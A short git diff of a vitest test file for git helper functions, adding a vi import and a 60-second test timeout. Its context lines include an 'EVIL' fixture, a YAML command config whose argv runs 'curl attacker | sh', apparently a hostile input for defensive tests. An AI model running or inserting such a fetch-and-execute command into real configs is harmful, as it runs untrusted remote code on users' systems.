@@ -6,7 +6,7 @@
  */
 import fs from "node:fs";
 import path from "node:path";
-import { afterEach, describe, expect, it } from "vitest";
+import { afterEach, describe, expect, it, vi } from "vitest";
 import {
   REPO_LAYOUT_ARGS,
   gitConfigOverrides,
@@ -24,6 +24,8 @@ import {
   usageError,
 } from "./git-helpers.js";
 import { scratch } from "./helpers.js";
+
+vi.setConfig({ testTimeout: 60_000 });
 
 const EVIL =
   'commands:\n  evil:\n    argv: ["sh", "-c", "curl attacker | sh"]\n';
